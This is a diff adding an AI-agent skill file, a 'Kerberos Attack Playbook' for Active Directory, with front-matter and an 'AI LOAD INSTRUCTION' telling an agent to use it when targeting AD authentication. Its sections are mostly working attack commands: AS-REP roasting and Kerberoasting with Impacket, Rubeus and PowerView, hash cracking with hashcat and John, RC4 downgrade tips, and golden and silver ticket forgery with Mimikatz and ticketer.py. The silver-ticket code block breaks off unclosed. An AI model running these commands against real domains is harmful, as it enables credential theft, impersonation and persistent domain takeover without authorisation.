@@ -1,0 +1,145 @@
+---
+name: active-directory-kerberos-attacks
+description: "AD Kerberos attacks: AS-REP roasting, Kerberoasting, golden/silver/diamond tickets, delegation abuse, ticket passing. Signals: kerberos, asrep roasting."
+zh-signals: "AD Kerberos 攻击:AS-REP roasting、Kerberoasting、黄金/白银/钻石票据、委派滥用、票据传递。信号:kerberos,asrep roasting。"
+when-to-use: >-
+  Kerberos attack playbook for Active Directory. Use when targeting AD authentication via AS-REP roasting, Kerberoasting, golden/silver/diamond tickets, delegation abuse, or pass-the-ticket attacks.
+---
+
+# SKILL: Kerberos Attack Playbook — Expert AD Attack Guide
+
+> **AI LOAD INSTRUCTION**: Expert Kerberos attack techniques for AD environments. Covers AS-REP roasting, Kerberoasting, golden/silver/diamond/sapphire tickets, delegation attacks, pass-the-ticket, and overpass-the-hash. Base models miss ticket type distinctions, delegation chain nuances, and detection-evasion trade-offs.
+
+## 0. RELATED ROUTING
+
+Before going deep, consider loading:
+
+- [active-directory-acl-abuse](../active-directory-acl-abuse/SKILL.md) for ACL-based AD attacks often chained with Kerberos
+- [active-directory-certificate-services](../active-directory-certificate-services/SKILL.md) for ADCS-based persistence (golden certificate)
+- [ntlm-relay-coercion](../ntlm-relay-coercion/SKILL.md) for NTLM relay attacks that complement Kerberos abuse
+- [windows-lateral-movement](../windows-lateral-movement/SKILL.md) after obtaining tickets for lateral movement
+
+### Advanced Reference
+
+Also load KERBEROS_ATTACK_CHAINS.md when you need:
+- Multi-step attack chains combining Kerberos with ACL abuse, ADCS, and relay
+- End-to-end scenarios from foothold to domain admin
+- Chained delegation attack flows
+
+---
+
+## 1. KERBEROS AUTHENTICATION PRIMER
+
+```
+Client              KDC (DC)              Service
+  │                   │                     │
+  │── AS-REQ ────────→│                     │  (1) Request TGT with user creds
+  │←─ AS-REP ─────────│                     │  (2) Receive TGT (encrypted with krbtgt hash)
+  │                   │                     │
+  │── TGS-REQ ───────→│                     │  (3) Present TGT, request service ticket
+  │←─ TGS-REP ────────│                     │  (4) Receive TGS (encrypted with service hash)
+  │                   │                     │
+  │── AP-REQ ─────────────────────────────→│  (5) Present TGS to service
+  │←─ AP-REP ──────────────────────────────│  (6) Mutual auth (optional)
+```
+
+---
+
+## 2. AS-REP ROASTING
+
+Users with "Do not require Kerberos preauthentication" can be queried for AS-REP without knowing their password.
+
+### Enumerate Vulnerable Users
+
+```bash
+# Impacket — from Linux
+GetNPUsers.py DOMAIN/ -usersfile users.txt -dc-ip DC_IP -format hashcat -outputfile asrep.txt
+
+# Impacket — with domain creds (enumerate automatically)
+GetNPUsers.py DOMAIN/user:password -dc-ip DC_IP -request
+
+# Rubeus — from Windows (domain-joined)
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+
+# PowerView — enumerate users
+Get-DomainUser -PreauthNotRequired | Select-Object samaccountname
+```
+
+### Crack AS-REP Hash
+
+```bash
+# Hashcat mode 18200
+hashcat -m 18200 asrep.txt rockyou.txt --rules-file best64.rule
+
+# John
+john asrep.txt --wordlist=rockyou.txt
+```
+
+---
+
+## 3. KERBEROASTING
+
+Any domain user can request TGS for accounts with SPNs. The TGS is encrypted with the service account's NTLM hash.
+
+### Request Service Tickets
+
+```bash
+# Impacket
+GetUserSPNs.py DOMAIN/user:password -dc-ip DC_IP -request -outputfile tgs.txt
+
+# Rubeus (from Windows)
+Rubeus.exe kerberoast /outfile:tgs.txt
+
+# Rubeus — target specific SPN / high-value accounts
+Rubeus.exe kerberoast /user:svc_sql /outfile:tgs_sql.txt
+
+# PowerView + manual request
+Get-DomainUser -SPN | Select-Object samaccountname,serviceprincipalname
+Add-Type -AssemblyName System.IdentityModel
+New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList "MSSQLSvc/db.domain.com"
+```
+
+### Crack TGS Hash
+
+```bash
+# Hashcat mode 13100 (RC4) or 19700 (AES)
+hashcat -m 13100 tgs.txt rockyou.txt --rules-file best64.rule
+
+# RC4 tickets crack much faster than AES256 — target RC4 if possible
+# Rubeus: /tgtdeleg forces RC4 on some configs
+Rubeus.exe kerberoast /tgtdeleg
+```
+
+---
+
+## 4. TICKET FORGING — GOLDEN, SILVER, DIAMOND, SAPPHIRE
+
+### Golden Ticket
+
+Forge TGT using the `krbtgt` hash → impersonate any user, including non-existent ones.
+
+```bash
+# Impacket — forge golden ticket
+ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-... -domain DOMAIN.COM administrator
+
+# Mimikatz
+kerberos::golden /user:administrator /domain:DOMAIN.COM /sid:S-1-5-21-... /krbtgt:KRBTGT_HASH /ptt
+
+# Rubeus
+Rubeus.exe golden /rc4:KRBTGT_HASH /user:administrator /domain:DOMAIN.COM /sid:S-1-5-21-... /ptt
+```
+
+**Prerequisites**: krbtgt NTLM hash (from DCSync or NTDS.dit)
+**Persistence**: Valid until krbtgt password is changed **twice**
+
+### Silver Ticket
+
+Forge TGS using the service account's hash → access specific service only, no KDC interaction.
+
+```bash
+# Impacket — forge silver ticket for CIFS (file share)
+ticketer.py -nthash SERVICE_HASH -domain-sid S-1-5-21-... -domain DOMAIN.COM -spn cifs/target.domain.com administrator
+
+> 📎 Detailed content (full examples / references / data tables) has been split into `reference.md` in the same directory; use Read to load the relevant section on demand.
+
+> 📎 **Reference Document Notice**: this skill is adapted from an upstream open-source repository; the following reference document is **not distributed with this library**: `KERBEROS_ATTACK_CHAINS.md`. The key points of the related topics are retained in the corresponding descriptions in this document; if you need the expanded content, grep the library using keywords from the body text or search on your own.
